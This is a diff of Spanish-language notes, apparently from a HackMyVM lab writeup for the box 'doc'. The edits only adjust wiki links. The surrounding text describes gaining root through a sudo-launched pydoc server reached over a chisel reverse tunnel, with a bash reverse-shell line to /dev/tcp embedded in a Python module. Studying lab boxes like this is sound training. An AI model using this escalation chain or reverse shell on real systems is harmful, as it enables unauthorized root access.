@@ -43,7 +43,7 @@ web (Traffic Offense Management) → `/admin/login.php` **SQLi** (`sqlmap`, bool
 
 ## Root — sudo pydoc server + chisel
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo) · [[Reenvío de puertos local y remoto]] · [[chisel]] · [[pydoc -p - servidor que ejecuta módulos]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo) · [[Reenvío de puertos local y remoto]] · [[chisel]]
 >
 > 1. `sudo -l` → `NOPASSWD: /usr/bin/doc`. `strings /usr/bin/doc` → corre `pydoc3.9 -p 7890` (servidor de doc en `localhost`).
 > 2. El servidor pydoc sirve/ejecuta **módulos Python** del sistema. Reenvío el 7890 con `chisel client ... R:7890:127.0.0.1:7890`, creo un `.py` con `os.system("bash -i >& /dev/tcp/.../1234 0>&1")`, y lo invoco desde el navegador por el puerto reenviado.
@@ -53,7 +53,7 @@ web (Traffic Offense Management) → `/admin/login.php` **SQLi** (`sqlmap`, bool
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[sqlmap]] · [[chisel]] · [[pydoc -p - servidor que ejecuta módulos]] (`probado:` → fecha real **solo si lo corrí**, `contexto: hackmyvm-doc`)
+- [ ] Técnicas que alimenta este box → [[sqlmap]] · [[chisel]] · [[Enumeración de privesc Linux - matriz de referencia]] (`probado:` → fecha real **solo si lo corrí**, `contexto: hackmyvm-doc`)
 - [ ] Candidato a zettel: **`pydoc -p` como RCE** — un `sudo` que lanza un servidor pydoc deja ejecutar módulos Python arbitrarios como root. Enlace naranja arriba.
 - [ ] Candidato a fila de matriz: **servidor local privilegiado alcanzado por túnel reverso** (chisel `R:`) — comparte patrón con [[@htb-servmon]].
 
